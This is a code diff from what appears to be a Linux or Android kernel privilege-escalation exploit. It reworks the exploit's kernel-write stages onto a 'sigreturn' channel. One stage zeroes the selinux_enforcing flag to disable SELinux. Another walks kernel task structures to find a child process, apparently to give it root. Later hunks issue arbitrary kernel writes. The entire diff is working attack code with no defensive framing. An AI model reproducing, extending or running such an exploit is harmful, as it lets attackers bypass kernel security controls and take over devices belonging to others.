@@ -47,7 +47,7 @@ namespace lsprivilege::session::backend {
                                  uint32_t attempts, useconds_t settle_usec,
                                  write_stage_verify_fn verify, void *context,
                                  int32_t leaf) {
-            if (!attack::in_direct_map(target)) {
+            if (!route::sigreturn_is_kernel_address(target)) {
                 pr_warning("%s: target 0x%016zx is outside the direct map, not "
                            "attempting\n", stage, target);
                 return false;
@@ -74,14 +74,16 @@ namespace lsprivilege::session::backend {
 
         template <class M>
         StageResult w1(ExploitSession &session) {
-            if (attack::check_selinux_off()) {
-                pr_success("SELinux already permissive\n");
-                return StageResult::Continue;
-            }
+            const profile::kernel_offsets *values = session.profile.values();
+            if (!values) return StageResult::Failed;
+            const bool already_permissive = attack::check_selinux_off() != 0;
+            if (already_permissive) pr_success("SELinux already permissive\n");
+            /* The channel bootstrap is the first write; run it even when the
+             * flag is already clear so W2/W3 have a channel to use. */
             const Status ok = retry_write_stage<M>(
                 session, "W1: SELinux",
-                session.addresses.data_alias(profile::selinux_enforcing()),
-                memory::WriteMode::Zero, session.profile.w1_attempts(),
+                route::sigreturn_image_address(values->offsets.selinux_enforcing),
+                memory::WriteMode::Zero, already_permissive ? 1 : session.profile.w1_attempts(),
                 session.profile.w1_settle_us(), victim::verify_selinux_stage,
                 nullptr, 0);
             if (!ok) {
@@ -101,9 +103,10 @@ namespace lsprivilege::session::backend {
                 pr_warning("fork failed\n");
                 return false;
             }
-            const uintptr_t child_task = spawned->task;
+            const uintptr_t child_task = route::sigreturn_find_task(pipes.child());
             if (!child_task) {
-                pr_warning("perf leak did not reproduce; retrying next run\n");
+                pr_warning("channel task walk did not find child pid=%d\n",
+                           pipes.child());
                 const pid_t unrooted = pipes.release_child();
                 if (unrooted > 0) {
                     kill(-unrooted, SIGKILL);
@@ -228,8 +231,8 @@ namespace lsprivilege::session::backend {
         pr_info("=== %s === target=0x%016zx mode=%d leaf=%d\n", desc,
                 request.target, static_cast<int32_t>(request.mode),
                 !request.preserve_child);
-        if (!attack::in_direct_map(request.target)) {
-            pr_warning("  target is outside the direct map, not writing\n");
+        if (!route::sigreturn_is_kernel_address(request.target)) {
+            pr_warning("  target is not a kernel address, not writing\n");
             return 0;
         }
         return route::sigreturn_attack_write(session, request);
